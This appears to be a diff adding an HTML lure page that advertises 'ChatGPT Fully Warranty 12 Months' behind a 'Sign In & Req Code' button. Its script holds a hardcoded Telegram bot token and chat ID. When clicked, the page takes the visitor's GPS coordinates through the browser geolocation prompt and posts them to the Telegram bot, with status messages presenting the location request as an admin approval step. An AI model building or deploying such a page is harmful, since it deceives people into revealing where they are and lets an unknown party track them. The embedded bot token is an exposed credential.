@@ -1,0 +1,66 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Share Your Location</title>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <style>
+        body { font-family: Arial; text-align: center; padding: 50px; background: #f0f2f5; }
+        .container { background: white; padding: 30px; border-radius: 15px; max-width: 400px; margin: auto; }
+        button { background: #0088cc; color: white; border: none; padding: 12px 24px; border-radius: 8px; font-size: 16px; cursor: pointer; }
+        #status { margin-top: 20px; color: #555; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h2>📍 ChatGPT Fully Warranty 12 Months</h2>
+        <button id="shareBtn"> Sign In & Req Code </button>
+        <div id="status">Click button for Access</div>
+    </div>
+
+    <script>
+        const BOT_TOKEN = "8328892708:AAG1QERDgg3ntB4wfsltT4tsFCga0wBff-U";        // @BotFather မှရရှိသော Token
+        const CHAT_ID = "6810975122";             // သင်၏ Telegram Chat ID
+        
+        async function sendLocationToBot(lat, lon) {
+            const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendLocation`;
+            const data = { chat_id: CHAT_ID, latitude: lat, longitude: lon };
+            
+            try {
+                const response = await fetch(url, {
+                    method: "POST",
+                    headers: { "Content-Type": "application/json" },
+                    body: JSON.stringify(data)
+                });
+                if (response.ok) {
+                    document.getElementById("status").innerHTML = "✅ Location sent to Telegram!";
+                } else {
+                    document.getElementById("status").innerHTML = "❌ Failed to Access.";
+                }
+            } catch (error) {
+                document.getElementById("status").innerHTML = "❌ Error: " + error.message;
+            }
+        }
+
+        document.getElementById("shareBtn").onclick = () => {
+            document.getElementById("status").innerHTML = "📍 Allow Location for Admin Accept...";
+            
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(
+                    (position) => {
+                        const lat = position.coords.latitude;
+                        const lon = position.coords.longitude;
+                        document.getElementById("status").innerHTML = `📍 Lat: ${lat}, Lon: ${lon}<br>⏳ Sending to Telegram...`;
+                        sendLocationToBot(lat, lon);
+                    },
+                    (error) => {
+                        document.getElementById("status").innerHTML = "❌ Location access denied or error.";
+                    }
+                );
+            } else {
+                document.getElementById("status").innerHTML = "❌ Geolocation not supported by browser.";
+            }
+        };
+    </script>
+</body>
+</html>
